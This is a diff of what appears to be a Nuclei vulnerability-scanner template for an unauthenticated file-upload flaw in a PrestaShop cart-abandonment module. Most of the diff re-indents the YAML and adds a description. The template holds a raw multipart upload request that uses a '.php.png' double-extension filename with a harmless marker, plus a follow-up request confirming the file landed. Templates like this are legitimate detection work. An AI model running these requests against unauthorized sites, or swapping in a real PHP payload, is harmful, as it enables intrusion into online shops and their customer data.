@@ -5,8 +5,8 @@ info:
   author: MaStErChO
   severity: critical
   reference:
-    - https://www.openservis.cz/prestashop-blog/nejcastejsi-utoky-v-roce-2023-seznam-deravych-modulu-nemate-nejaky-z-nich-na-e-shopu-i-vy/
-    - https://dh42.com/blog/prestashop-security/
+  - https://www.openservis.cz/prestashop-blog/nejcastejsi-utoky-v-roce-2023-seznam-deravych-modulu-nemate-nejaky-z-nich-na-e-shopu-i-vy/
+  - https://dh42.com/blog/prestashop-security/
   metadata:
     verified: true
     max-request: 2
@@ -16,6 +16,7 @@ info:
     vendor: apollotheme
   tags: intrusive,file-upload,cartabandonmentpro,prestashop,vuln
 
+  description: A Prestashop module has a critical flaw allowing unauthorized file uploads. This could enable attackers to install malicious software, severely compromising your website and customer data. The IT team should immediately update or remove the vulnerable 'Cart Abandonment Pro' module.
 flow: http(1) && http(2)
 
 variables:
@@ -23,59 +24,59 @@ variables:
   string: '{{rand_base(7, "abc")}}'
 
 http:
-  - raw:
-      - |
-        POST /modules/{{paths}}/upload.php HTTP/1.1
-        Host: {{Hostname}}
-        Content-Type: multipart/form-data; boundary=xYzZY
+- raw:
+  - |
+    POST /modules/{{paths}}/upload.php HTTP/1.1
+    Host: {{Hostname}}
+    Content-Type: multipart/form-data; boundary=xYzZY
 
-        --xYzZY
-        Content-Disposition: form-data; name="image"; filename="{{filename}}.php.png"
-        Content-Type: image/png
+    --xYzZY
+    Content-Disposition: form-data; name="image"; filename="{{filename}}.php.png"
+    Content-Type: image/png
 
-        <html>
-        <!-- {{string}} -->
-        </html>
+    <html>
+    <!-- {{string}} -->
+    </html>
 
-        --xYzZY--
+    --xYzZY--
 
-    payloads:
-      paths:
-        - 'cartabandonmentpro'
-        - 'cartabandonmentproOld'
-        - 'cartabandonmentpro_Old'
-        - 'cartabandonmentpro2'
-        - 'pscartabandonmentpro'
+  payloads:
+    paths:
+    - 'cartabandonmentpro'
+    - 'cartabandonmentproOld'
+    - 'cartabandonmentpro_Old'
+    - 'cartabandonmentpro2'
+    - 'pscartabandonmentpro'
 
-    stop-at-first-match: true
+  stop-at-first-match: true
 
-    matchers:
-      - type: dsl
-        dsl:
-          - 'contains(content_type, "text/html")'
-          - 'contains(body, "{{filename}}.php.png")'
-          - 'status_code == 200'
-        condition: and
-        internal: true
+  matchers:
+  - type: dsl
+    dsl:
+    - 'contains(content_type, "text/html")'
+    - 'contains(body, "{{filename}}.php.png")'
+    - 'status_code == 200'
+    condition: and
+    internal: true
 
-    extractors:
-      - type: regex
-        name: matched_path
-        part: request
-        internal: true
-        regex:
-          - '\/modules\/([^\/]+)\/'
+  extractors:
+  - type: regex
+    name: matched_path
+    part: request
+    internal: true
+    regex:
+    - '\/modules\/([^\/]+)\/'
 
-  - raw:
-      - |
-        GET {{matched_path}}uploads/{{filename}}.php.png HTTP/1.1
-        Host: {{Hostname}}
+- raw:
+  - |
+    GET {{matched_path}}uploads/{{filename}}.php.png HTTP/1.1
+    Host: {{Hostname}}
 
-    matchers:
-      - type: dsl
-        dsl:
-          - 'contains(content_type, "image/png")'
-          - 'contains(body, "{{string}}")'
-          - 'status_code == 200'
-        condition: and
+  matchers:
+  - type: dsl
+    dsl:
+    - 'contains(content_type, "image/png")'
+    - 'contains(body, "{{string}}")'
+    - 'status_code == 200'
+    condition: and
 # digest: 490a004630440220549b45136d6ec41cd6c7bcc90aa595369ede243a6a3b731ea20264b670e370e402206c03ae05aaf7af9aa4cdce78cb06baba8bac8ddfd3d6501dbc02d8460fc05554:922c64590222798bb761d5b6d8e72950
